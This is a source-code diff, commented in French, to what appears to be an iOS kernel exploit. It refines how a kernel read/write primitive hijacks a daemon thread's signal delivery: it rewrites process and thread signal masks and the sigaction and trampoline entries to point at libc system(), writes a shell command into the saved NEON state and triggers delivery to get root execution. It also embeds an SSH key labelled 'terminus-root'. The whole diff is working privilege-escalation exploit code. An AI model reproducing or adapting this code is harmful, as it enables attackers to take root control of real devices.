@@ -2119,9 +2119,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 return KRWStatusPrimitiveFailed;
             };
 
-            const int sig = 29;                      // SIGINFO, libre
-            const uint32_t bit = 1U << (sig - 1);
-            const uint64_t bitw = ((uint64_t)bit) << 32;
+            // v242 : ecriture en rafale, SANS quiesce.  sW() draine le
+            // pool ANE pendant 3 s avant chaque ecriture : c'est ce qui
+            // laissait ~20 s entre la charge utile et le declencheur.
+            int (^sWb)(uint64_t, uint64_t) = ^int(uint64_t a, uint64_t v) {
+                for (int i = 0; i < 2; i++) {
+                    int st = krw_kwrite64_f2b(a, v);
+                    if (st == KRWStatusOK) return st;
+                    usleep(60000);
+                }
+                krw_transport_quiesce(3000);
+                return krw_kwrite64_f2b(a, v);
+            };
+
+            int sig = 29;                     // v242 : choisi plus bas
+            uint32_t bit = 1U << (sig - 1);    // v242 : recalcule plus bas
+            uint64_t bitw = ((uint64_t)bit) << 32;
             const uint64_t astBSD = 0x80ULL;         // mesure v223
             int s42 = 0;
 
@@ -2139,8 +2152,19 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             NSString *pubKey = pubEnv && pubEnv[0]
                 ? [NSString stringWithUTF8String:pubEnv]
                 : @"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPc09Et7glzL/oEbJ2JNmqCNTkpXwQidbjcB9TlpABlA terminus-root";
-            [[NSFileManager defaultManager] removeItemAtPath:proofPath
-                                                      error:nil];
+            // v242 : l'app n'a pas le droit d'ecrire dans
+            // /private/var/tmp, donc elle ne peut pas supprimer une
+            // preuve ancienne : on la LIT au debut du run.
+            {
+                NSString *pre = [NSString stringWithContentsOfFile:proofPath
+                                                          encoding:NSUTF8StringEncoding
+                                                             error:nil];
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_PREUVE_DEBUT present=%d contenu=%@", pre ? 1 : 0,
+                    (pre && pre.length > 200)
+                        ? [pre substringToIndex:200]
+                        : (pre ?: @"(absent)")]];
+            }
             NSMutableString *script = [NSMutableString string];
             [script appendString:@"#!/bin/sh\n"];
             [script appendFormat:@"P=%@\n", proofPath];
@@ -2210,7 +2234,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // system n'a pas de contrainte de signature.
             NSString *dylibFull = [bundlePath
                 stringByAppendingPathComponent:@"root.dylib"];
-            NSString *cmdPath = @"id>/private/var/tmp/T";
+            NSString *cmdPath = @"id>/var/tmp/T";
             [self writeRunLog:[NSString stringWithFormat:
                 @"S42_DYLIB chemin=%@ present=%d commande=%@", dylibFull,
                 ([[NSFileManager defaultManager]
@@ -2296,6 +2320,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // On essaie le premier fil de la liste, puis le second.  Un fil
             // eligible est en attente (etat 0x01) et pas en cours d'execution
             // (0x04), et son appel systeme n'est pas sigsuspend (410).
+            // v242 : KRW_FIL choisit l'indice du fil (0, 1, 2).  Sans
+            // variable, on garde la preference pour la file de travail
+            // (368).  Choisir le fil par indice economise 6 operations
+            // ANE : le budget est de ~41 par run.
+            const char *filEnv = getenv("KRW_FIL");
+            int filPref = filEnv ? atoi(filEnv) : -1;
             uint64_t bU = 0, bTh = 0, bSaved = 0;
             uint32_t bState = 0;
             int bSys = -999;
@@ -2326,6 +2356,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     cand[0], cand[1], cand[2], s42]];
                 for (int c = 0; c < 3; c++) {
                     uint64_t u = cand[c];
+                    if (filPref >= 0 && c != filPref) continue;
                     if (!safe(u) || u == 0) continue;
                     uint64_t th = u - 0x5d0;
                     // l'etat du fil, avec reessais : un daemon tres
@@ -2418,6 +2449,78 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             if (!canInject) {
                 [self writeRunLog:@"S42_REJET aucun fil eligible"];
             }
+            // ---------- 2bis) les signaux ----------
+            // v242 : le niveau PROCESSUS, que notre code ne touchait jamais.
+            // La reference du fork ecrit p_sigignore &= ~bit,
+            // p_sigmask &= ~bit et p_sigcatch |= bit avant d'injecter.
+            // Mesure du run v241 bis : bit en attente, AST consomme, masque
+            // du fil retabli -> le noyau a traite l'AST sans livrer.
+            uint64_t w548 = 0, w550 = 0;
+            uint32_t pMask = 0, pIgnore = 0, pCatch = 0, pSiglist = 0;
+            if (ok && dp && safe(dp)) {
+                if (sR(dp + 0x548, &w548, 8) == KRWStatusOK) s42++;
+                if (sR(dp + 0x550, &w550, 8) == KRWStatusOK) s42++;
+                pMask = (uint32_t)(w548 & 0xffffffffULL);
+                pIgnore = (uint32_t)((w548 >> 32) & 0xffffffffULL);
+                pCatch = (uint32_t)(w550 & 0xffffffffULL);
+                pSiglist = (uint32_t)((w550 >> 32) & 0xffffffffULL);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_SIG mask=%#x ignore=%#x catch=%#x siglist=%#x "
+                    @"ops=%d", pMask, pIgnore, pCatch, pSiglist, s42]];
+            }
+            // le masque et la liste d'attente du fil retenu
+            uint64_t sigWord = 0, maskWord = 0;
+            uint32_t thMask = 0;
+            if (canInject) {
+                if (sR(bU + 0xf0, &sigWord, 8) == KRWStatusOK) s42++;
+                if (sR(bU + 0xf8, &maskWord, 8) == KRWStatusOK) s42++;
+                thMask = (uint32_t)((maskWord >> 32) & 0xffffffffULL);
+            }
+            // le signal : libre dans le processus et, de preference, non
+            // bloque dans le masque du fil (libdispatch le retablit au reveil)
+            static const int kCand[] = {
+                29, 28, 27, 26, 25, 24, 30, 31, 13, 5, 4, 8, 10, 11, 12, 7
+            };
+            int sigEssais = 0, sigPasse = -1;
+            if (canInject) {
+                // passe 0 : on exige un signal non bloque dans le masque du
+                // fil (libdispatch retablit ce masque au reveil, donc effacer
+                // le bit serait une fenetre de plus).  passe 1 : on accepte
+                // un signal bloque, le bit du masque sera efface avant la
+                // rafale.
+                for (int passe = 0; passe < 2 && sigPasse < 0; passe++) {
+                    for (unsigned i = 0; i < sizeof(kCand) / sizeof(kCand[0]);
+                         i++) {
+                        int s = kCand[i];
+                        uint32_t b = 1U << (s - 1);
+                        if (pIgnore & b) continue;
+                        if (pCatch & b) continue;
+                        if (passe == 0 && (thMask & b)) continue;
+                        uint64_t a = 0, t = 0;
+                        if (sR(dp + 0x190 + (uint64_t)s * 8, &a, 8) !=
+                            KRWStatusOK) continue;
+                        if (sR(dp + 0x190 + 0x100 + (uint64_t)s * 8, &t, 8) !=
+                            KRWStatusOK) continue;
+                        s42 += 2;
+                        sigEssais++;
+                        if (a != 0 || t != 0) continue;
+                        sig = s;
+                        bit = b;
+                        bitw = ((uint64_t)b) << 32;
+                        sigPasse = passe;
+                        break;
+                    }
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_SIG_CHOIX sig=%d bit=%#x essais=%d passe=%d "
+                    @"masque_fil=%#x ops=%d", sig, bit, sigEssais, sigPasse,
+                    thMask, s42]];
+                if (sigPasse < 0) {
+                    [self writeRunLog:@"S42_REJET aucun signal libre"];
+                    canInject = NO;
+                }
+            }
+
 
             // v231 : le delai d'attente du kevent64 (x4 du contexte
             // sauvegarde, a sv+0x28).  Non nul, le fil se reveille tout
@@ -2469,17 +2572,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
             }
 
-            // ---------- 4) l'armement ----------
+            // ---------- 4) la charge utile du run precedent ----------
+            // La chaine est-elle encore dans l'etat NEON ?  Si oui, le fil ne
+            // s'est pas reveille depuis le dernier run.
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
             void *sy = dlsym(RTLD_DEFAULT, "system");
             uint64_t systemAddr =
                 ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
-            q40 = krw_transport_quiesce(3000);
-            // controle de vitalite (le fork) : le pointeur d'etat
-            // sauvegarde doit etre inchange, sinon le cadre serait
-            // construit a partir d'un autre sp et l'adresse de la charge
-            // utile serait fausse
             if (canInject) {
                 uint64_t svNow = 0;
                 if (sR(bTh + 0x108, &svNow, 8) != KRWStatusOK ||
@@ -2492,131 +2592,148 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     s42++;
                 }
             }
-            int wTramp = -1, wAct = -1, nW = 0, nq = 0;
+            uint64_t q0 = 0, q1 = 0;
             if (canInject) {
+                if (sR(bNeon + 16, &q0, 8) == KRWStatusOK) s42++;
+                if (sR(bNeon + 24, &q1, 8) == KRWStatusOK) s42++;
+                // « id>/var/tmp/T » : q0 = 2f7261762f3e6469,
+                //                     q1 = 000000542f706d74
+                int intact = (q0 == 0x2f7261762f3e6469ULL &&
+                              q1 == 0x000000542f706d74ULL) ? 1 : 0;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_VERIF siglist=%#x sigmask=%#x ast=%#llx q0=%#llx "
+                    @"q1=%#llx intact=%d charge=%#llx system=%#llx ops=%d",
+                    (uint32_t)((sigWord >> 32) & 0xffffffffULL), thMask,
+                    bAst, q0, q1, intact, payloadAddr, systemAddr, s42]];
+            }
+
+            // ---------- 5) les champs permanents ----------
+            // Le niveau PROCESSUS d'abord, puis ps_sigact/ps_trampact, puis le
+            // masque du fil.  Aucun n'est destructeur pour la charge utile :
+            // ils sont ecrits AVANT la rafale.
+            int wProc = 0, wTramp = -1, wAct = -1, wMasq = -1;
+            if (canInject) {
+                uint64_t n548 = (uint64_t)(pMask & ~bit) |
+                                ((uint64_t)(pIgnore & ~bit) << 32);
+                uint64_t n550 = (uint64_t)(pCatch | bit) |
+                                ((uint64_t)pSiglist << 32);
+                if (sW(dp + 0x548, n548) == KRWStatusOK) wProc++;
+                if (sW(dp + 0x550, n550) == KRWStatusOK) wProc++;
+                s42 += 2;
                 wTramp = sW(trampAddr, systemAddr);
                 wAct = sW(actAddr, payloadAddr);
                 s42 += 2;
-                // la charge utile, dans l'etat NEON sauvegarde : le noyau la
-                // recopie dans le cadre a la livraison (mctx.ns + 16)
-                const char *cmd = cmdPath.fileSystemRepresentation;
-                size_t cmdLen = strlen(cmd);
-                nq = (int)((cmdLen + 1 + 7) / 8);
-                if (nq > 25) nq = 25;
-                uint64_t payload[25];
-                memset(payload, 0, sizeof(payload));
-                memcpy(payload, cmd, cmdLen);
-                for (int k = 0; k < nq; k++) {
-                    if (sW(bNeon + 16 + (uint64_t)k * 8, payload[k]) ==
-                        KRWStatusOK) {
-                        nW++;
-                    }
+                if ((thMask & bit) != 0) {
+                    wMasq = sW(bU + 0xf8, maskWord & ~bitw);
                     s42++;
+                } else {
+                    wMasq = KRWStatusOK;
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_PAYLOAD ecrits=%d/%d charge=%#llx system=%#llx "
-                    @"tramp=%d act=%d ops=%d", nW, nq, payloadAddr,
-                    systemAddr, wTramp, wAct, s42]];
-                if (nW < nq || wTramp != KRWStatusOK ||
-                    wAct != KRWStatusOK) {
-                    sW(actAddr, 0);
-                    sW(trampAddr, 0);
-                    s42 += 2;
-                    [self writeRunLog:
-                        @"S42_ABORT armement incomplet -> champs remis a 0"];
+                    @"S42_CHAMPS proc=%d/2 tramp=%d act=%d masque=%d "
+                    @"n548=%#llx n550=%#llx ops=%d", wProc, wTramp, wAct,
+                    wMasq, n548, n550, s42]];
+                if (wProc < 2 || wTramp != KRWStatusOK ||
+                    wAct != KRWStatusOK || wMasq != KRWStatusOK) {
                     canInject = NO;
                 }
             }
 
-            // ---------- 5) le declencheur ----------
+            // ---------- 6) la rafale ----------
+            // Un seul quiesce, puis la charge utile et le declencheur a la
+            // suite : ~25 ms par ecriture, fenetre ~150 ms au lieu de ~20 s.
+            // La commande est ecrite DEUX fois (neon+16 et neon+32) : elle
+            // atterrit en ns+0 et ns+16, donc une des copies est a coup sur a
+            // l'adresse passee dans x0 (frameSP + 0x1c0), que le noyau copie
+            // q[0] vers ns+0 (mesure du fork) ou l'etat entier (en-tete
+            // compris) vers ns+0.
+            const char *cmd = cmdPath.fileSystemRepresentation;
+            size_t cmdLen = strlen(cmd);
+            uint64_t payload[4];
+            memset(payload, 0, sizeof(payload));
+            memcpy(payload, cmd, cmdLen);
+            memcpy(payload + 2, cmd, cmdLen);
+            int wP = 0, wS = -1, wA = -1;
             if (canInject) {
-                uint64_t sigWord = 0;
-                uint64_t maskWord = 0;
-                if (sR(bU + 0xf0, &sigWord, 8) != KRWStatusOK) {
-                    canInject = NO;
-                } else {
-                    s42++;
-                }
-                if (sR(bU + 0xf8, &maskWord, 8) != KRWStatusOK) {
-                    canInject = NO;
-                } else {
-                    s42++;
-                }
-                if (canInject) {
-                    uint32_t sl = (uint32_t)((sigWord >> 32) &
-                                            0xffffffffULL);
-                    uint32_t sm = (uint32_t)((maskWord >> 32) &
-                                            0xffffffffULL);
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S42_ETAT siglist=%#x sigmask=%#x ast=%#llx "
-                        @"ops=%d", sl, sm, bAst, s42]];
-                    // le bit du masque : on l'efface (le fork le fait)
-                    if ((sm & bit) != 0) {
-                        sW(bU + 0xf8, maskWord & ~bitw);
-                        s42++;
+                krw_transport_quiesce(3000);
+                for (int k = 0; k < 4; k++) {
+                    if (sWb(bNeon + 16 + (uint64_t)k * 8, payload[k]) ==
+                        KRWStatusOK) {
+                        wP++;
                     }
-                    int wSig = sW(bU + 0xf0, sigWord | bitw);
-                    int wAst = sW(bTh + 0x430, bAst | (astBSD << 32));
-                    s42 += 2;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S42_ARME sig=%d ast=%d ops=%d", wSig, wAst,
-                        s42]];
-                    if (wSig != KRWStatusOK || wAst != KRWStatusOK) {
-                        canInject = NO;
-                    }
+                }
+                wS = sWb(bU + 0xf0, sigWord | bitw);
+                wA = sWb(bTh + 0x430, bAst | (astBSD << 32));
+                s42 += 6;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_RAFALE charge=%d/4 sig=%d ast=%d q0=%#llx q1=%#llx "
+                    @"adresse=%#llx ops=%d", wP, wS, wA, payload[0],
+                    payload[1], payloadAddr, s42]];
+                if (wP < 4 || wS != KRWStatusOK || wA != KRWStatusOK) {
+                    [self writeRunLog:@"S42_RAFALE_INCOMPLETE"];
+                    canInject = NO;
                 }
             }
 
-            // ---------- 6) le reveil ----------
-            static const char *const wakeNames[] = {
-                "com.apple.system.powerstate",
-                "com.apple.system.lowpowermode",
-                "com.apple.iokit.hid.displayStatus",
-                "com.apple.system.clock_set",
-                "com.apple.system.timezone",
-                "com.apple.system.config.network_change",
-                "com.apple.Terminus.wake",
-            };
-            const unsigned wakeCount =
-                sizeof(wakeNames) / sizeof(wakeNames[0]);
-            unsigned wakeIndex = 0, wakePosts = 0;
+            // ---------- 7) l'attente ----------
+            // La preuve est un access() dans NOTRE processus : gratuit, on la
+            // sonde toutes les 200 ms.  L'etat du noyau (bit + AST) est sonde
+            // a 30 s et 60 s : 2 operations ANE a chaque fois.
             int delivered = 0;
-            CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
-            int nextPoll = 0;
-            while (canInject &&
-                   CFAbsoluteTimeGetCurrent() - tWake < 120.0) {
-                // v238 : fseventsd se reveille sur un evenement du systeme
-                // de fichiers.  On cree donc un fichier dans le tmp de
-                // l'app a chaque tour (c'est aussi ce que fait le fork,
-                // qui cree un lien symbolique).
-                NSString *wakePath =
-                    [NSTemporaryDirectory()
-                        stringByAppendingPathComponent:@"w"];
-                [@"x" writeToFile:wakePath atomically:YES
-                          encoding:NSUTF8StringEncoding error:nil];
-                wakePosts++;
-                usleep(250000);
-                double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
-                if (elapsed < 200.0) continue;   // plus de sondage
-                nextPoll++;
-                if (nextPoll > 2) break;
-                uint64_t chk = 0;
-                uint32_t sl = 0;
-                int livre = 0;
-                if (safe(bU + 0xf0) &&
-                    sR(bU + 0xf0, &chk, sizeof(chk)) == KRWStatusOK) {
-                    s42++;
-                    sl = (uint32_t)((chk >> 32) & 0xffffffffULL);
-                    livre = (sl & bit) ? 0 : 1;
+            unsigned wakePosts = 0;
+            if (canInject) {
+                CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
+                double nextCheckAt = 45.0;
+                while (CFAbsoluteTimeGetCurrent() - tWake < 120.0) {
+                    // le declencheur : un fichier NEUF a chaque tour (v241
+                    // reecrivait le meme, que fseventsd pouvait coalescer)
+                    NSString *wakePath = [NSTemporaryDirectory()
+                        stringByAppendingPathComponent:
+                            [NSString stringWithFormat:@"w%u", wakePosts]];
+                    [@"x" writeToFile:wakePath atomically:YES
+                              encoding:NSUTF8StringEncoding error:nil];
+                    wakePosts++;
+                    if (access(proofPath.fileSystemRepresentation, F_OK) == 0) {
+                        delivered = 1;
+                        break;
+                    }
+                    usleep(200000);
+                    double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
+                    if (elapsed < nextCheckAt) continue;
+                    nextCheckAt += 45.0;
+                    if (nextCheckAt > 100.0) break;
+                    uint64_t chk = 0, astNow = 0;
+                    uint32_t sl = 0;
+                    int bitSet = -1, astSet = -1;
+                    if (sR(bU + 0xf0, &chk, 8) == KRWStatusOK) {
+                        s42++;
+                        sl = (uint32_t)((chk >> 32) & 0xffffffffULL);
+                        bitSet = (sl & bit) ? 1 : 0;
+                    }
+                    if (sR(bTh + 0x430, &astNow, 8) == KRWStatusOK) {
+                        s42++;
+                        astSet = (((astNow >> 32) & 0x80ULL) != 0) ? 1 : 0;
+                    }
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_WAIT t=%.0f s posts=%u siglist=%#x bit=%d "
+                        @"ast=%d livre=%d ops=%d", elapsed, wakePosts, sl,
+                        bitSet, astSet, delivered, s42]];
+                    if (bitSet == 0) {
+                        [self writeRunLog:@"S42_CONSOMME bit consomme : le "
+                            @"signal a ete livre"];
+                        break;
+                    }
+                    if (astSet == 0) {
+                        [self writeRunLog:@"S42_CONSOMME AST consomme sans "
+                            @"livraison : le fil s'est reveille"];
+                        break;
+                    }
                 }
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S42_WAIT t=%.0f s posts=%u siglist=%#x livre=%d "
-                    @"ops=%d", elapsed, wakePosts, sl, livre, s42]];
-                if (livre) { delivered = 1; break; }
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S42_WAKE_FIN posts=%u livre=%d", wakePosts, delivered]];
-            usleep(5000000);
+                @"S42_WAKE_FIN posts=%u livre=%d ops=%d", wakePosts,
+                delivered, s42]];
+            usleep(2000000);
 
             // ---------- 7) la preuve ----------
             {
